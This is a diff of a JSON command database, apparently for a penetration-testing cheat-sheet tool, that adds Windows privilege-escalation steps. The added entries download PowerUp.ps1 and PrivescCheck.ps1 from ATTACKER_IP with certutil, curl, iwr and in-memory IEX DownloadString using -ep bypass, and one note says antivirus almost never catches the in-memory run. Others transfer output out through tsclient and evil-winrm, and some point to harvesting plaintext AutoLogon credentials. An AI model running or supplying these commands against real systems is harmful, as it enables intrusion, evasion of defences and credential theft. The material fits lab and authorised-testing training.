@@ -17093,28 +17093,122 @@
   ],
   "alternatives": [
    {
-    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks",
-    "explanation": "PowerUp in memory - nothing on disk, hits every service / unquoted-path / autorun / autologon check in one shot",
-    "section": "POWERUP (IN MEMORY)",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\PowerUp.ps1 %TEMP%\\PowerUp.ps1\"",
+    "explanation": "RDP: PowerUp from the shared drive into your own Temp",
+    "section": "POWERUP — TRANSFER",
+    "route": "RDP"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/PowerUp.ps1 %TEMP%\\PowerUp.ps1\"",
+    "explanation": "HTTP from Kali when the share is not there",
+    "section": "POWERUP — TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirect was refused"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/PowerUp.ps1 %TEMP%\\PowerUp.ps1\"",
+    "explanation": "PowerUp over HTTP into %TEMP% - skip this and use in-memory IEX below if your box reaches Kali on 8081 and nothing is caught",
+    "section": "POWERUP — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/PowerUp.ps1 -o %TEMP%\\PowerUp.ps1\"",
+    "explanation": "curl.exe ships with Windows 10 1803+ / Server 2019+",
+    "section": "POWERUP — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked"
+   },
+   {
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/PowerUp.ps1 -OutFile %TEMP%\\PowerUp.ps1\"",
+    "explanation": "Invoke-WebRequest, launched from cmd so %TEMP% expands to the box user",
+    "section": "POWERUP — TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "curl is missing too"
+   },
+   {
+    "cmd": "upload /home/mark/evil/PowerUp.ps1 C:/Users/<USER>/AppData/Local/Temp/PowerUp.ps1",
+    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed",
+    "section": "POWERUP — TRANSFER",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the box cannot reach Kali on 8081"
+   },
+   {
+    "cmd": "cmd /c \"if exist %TEMP%\\PowerUp.ps1 (echo OK) else (echo MISSING)\"",
+    "explanation": "PowerUp is there? MISSING = Defender ate it or the download never completed",
+    "section": "POWERUP — TRANSFER"
+   },
+   {
+    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks | Out-File $env:TEMP\\pu.txt",
+    "explanation": "PREFERRED: PowerUp in memory, saved to pu.txt. No file ever touches disk unmarked - AV almost never catches this. $env:TEMP, not %TEMP%, because this is native PowerShell",
+    "section": "POWERUP — RUN",
     "route": "PowerShell (evil-winrm)"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
-    "explanation": "Same, launched from cmd",
-    "section": "POWERUP (IN MEMORY)",
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks > $env:TEMP\\pu.txt\"",
+    "explanation": "Same in-memory load, launched from cmd",
+    "section": "POWERUP — RUN",
     "route": "cmd (rev shell)"
    },
    {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
+    "cmd": "cmd /c \"powershell -ep bypass -c \\\"Import-Module %TEMP%\\PowerUp.ps1; Invoke-AllChecks\\\" > %TEMP%\\pu.txt\"",
+    "explanation": "Run PowerUp from the uploaded .ps1 instead of in-memory",
+    "section": "POWERUP — RUN",
+    "fallback": true,
+    "useWhen": "you ran TRANSFER above and prefer on-disk, or the in-memory IEX is blocked by AMSI"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended > $env:TEMP\\pc.txt\"",
     "explanation": "PrivescCheck -Extended - another in-memory enumerator, a good alternative when PowerUp is caught",
-    "section": "POWERUP (IN MEMORY)",
+    "section": "POWERUP — RUN",
     "fallback": true,
     "useWhen": "PowerUp is flagged too"
    },
    {
+    "cmd": "cmd /c \"type %TEMP%\\pu.txt\"",
+    "explanation": "Read the PowerUp capture on the box",
+    "section": "POWERUP — READ"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/pu.txt pu.txt",
+    "explanation": "evil-winrm: pull the capture back to Kali - forward slashes (strips backslashes). Saves to the folder you launched evil-winrm from",
+    "section": "POWERUP — READ",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
+   },
+   {
+    "cmd": "cmd /c \"copy %TEMP%\\pu.txt \\\\tsclient\\evil\\pu.txt\"",
+    "explanation": "RDP: copy to ~/evil through the shared drive",
+    "section": "POWERUP — READ",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "you want the file on Kali"
+   },
+   {
+    "cmd": "peasread pu.txt",
+    "explanation": "On Kali: peasread turns the capture into a ranked list",
+    "section": "POWERUP — READ",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "you pulled the file back and want the ranked output"
+   },
+   {
     "cmd": "",
     "step": true,
-    "section": "READ POWERUP",
+    "section": "POWERUP — READ",
     "explanation": "Every PowerUp finding prints an AbuseFunction line - that is literally the one-liner that exploits it. Services, unquoted paths and AlwaysInstallElevated each route to their dedicated card.",
     "links": [
      [
@@ -17134,7 +17228,7 @@
    {
     "cmd": "",
     "step": true,
-    "section": "READ POWERUP",
+    "section": "POWERUP — READ",
     "explanation": "AutoLogon credentials: PowerUp prints the plaintext DefaultPassword if the Winlogon hive has it - this is often a domain credential.",
     "links": [
      [
